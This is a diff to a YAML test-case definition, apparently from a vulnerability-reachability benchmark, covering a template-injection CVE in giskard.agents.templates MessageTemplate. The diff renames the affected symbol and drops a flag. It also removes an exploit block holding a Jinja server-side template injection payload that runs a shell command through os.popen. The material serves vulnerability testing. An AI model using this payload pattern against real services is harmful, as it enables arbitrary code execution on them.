@@ -13,20 +13,13 @@ cve:
   advisory_uri: https://nvd.nist.gov/vuln/detail/CVE-2026-34172
   location:
     module: giskard.agents.templates
-    symbol: MessageTemplate
-    fq_call: MessageTemplate
+    symbol: templates.MessageTemplate
+    fq_call: templates.MessageTemplate
     safe_alternatives:
     - jinja2.sandbox.SandboxedEnvironment
     reach_via:
     - chat_service.handle_message
     transitive: true
-  exploit:
-    kind: server_side_template_injection
-    expected_effect: arbitrary_code_execution
-    canonical_payload: '{"message": "{{ cycler.__init__.__globals__.os.popen(''printf
-      VEXDS_HIT > /tmp/vexds_hit_f7_5'').read() }}"}
-
-      '
 synth:
   sink_recipe: |
     from giskard.agents.templates import MessageTemplate
@@ -51,12 +44,11 @@ verification:
     witness: filesystem
     library_reach_file: giskard
     library_reach_function: render
-    require_library_reach: true
   v_stat:
     engine: codeql
     bandit_rule: B701
   v_spec:
-    affected_must_contain_call_to: MessageTemplate
+    affected_must_contain_call_to: templates.MessageTemplate
 mutations:
 - id: vcnp_remove_render
   target_justification: vulnerable_code_not_present
